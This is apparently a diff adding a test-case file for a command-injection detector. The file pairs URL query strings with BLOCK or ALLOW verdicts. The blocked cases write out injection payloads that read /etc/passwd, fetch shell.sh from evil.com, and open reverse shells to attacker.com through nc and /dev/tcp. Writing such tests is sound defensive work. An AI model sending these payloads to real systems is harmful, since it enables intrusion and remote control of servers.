@@ -1,0 +1,53 @@
+# Command Injection Detection Test Cases
+# Format: URL Encoded Test | Expected Result (BLOCK/ALLOW)
+
+# Unix Commands
+?cmd=;ls | BLOCK
+?cmd=;cat /etc/passwd | BLOCK
+?cmd=;whoami | BLOCK
+?cmd=;id | BLOCK
+?cmd=;pwd | BLOCK
+?cmd=;uname -a | BLOCK
+?cmd=;ls -la | BLOCK
+?cmd=;ps aux | BLOCK
+?cmd=;netstat -tulpn | BLOCK
+
+# Pipe-based Commands
+?cmd=|cat /etc/passwd | BLOCK
+?cmd=|ls -la | BLOCK
+?cmd=|whoami | BLOCK
+
+# Backtick Execution
+?cmd=`whoami` | BLOCK
+?cmd=`cat /etc/passwd` | BLOCK
+?cmd=ls -l `pwd` | BLOCK
+
+# $() Execution
+?cmd=$(whoami) | BLOCK
+?cmd=$(cat /etc/passwd) | BLOCK
+
+# Double Commands
+?cmd=ls;ls | BLOCK
+?cmd=id;id | BLOCK
+
+# Combined Attacks
+?cmd=;cat /etc/passwd|grep root | BLOCK
+?cmd=|wget http://evil.com/shell.sh | BLOCK
+
+# Common Attack Patterns
+?cmd=;curl http://evil.com/shell.sh -o /tmp/sh | BLOCK
+?cmd=;nc -e /bin/bash attacker.com 4444 | BLOCK
+?cmd=;bash -i >& /dev/tcp/attacker/4444 0>&1 | BLOCK
+
+# Encoding Variations
+?cmd=%3Bwhoami | BLOCK
+?cmd=%7Cid | BLOCK
+?cmd=%24%28whoami%29 | BLOCK
+
+# False Positives (should be allowed)
+?cmd=get | ALLOW
+?cmd=post | ALLOW
+?cmd=update | ALLOW
+?cmd=delete | ALLOW
+?q=hello | ALLOW
+?q=whoami-am-i | ALLOW
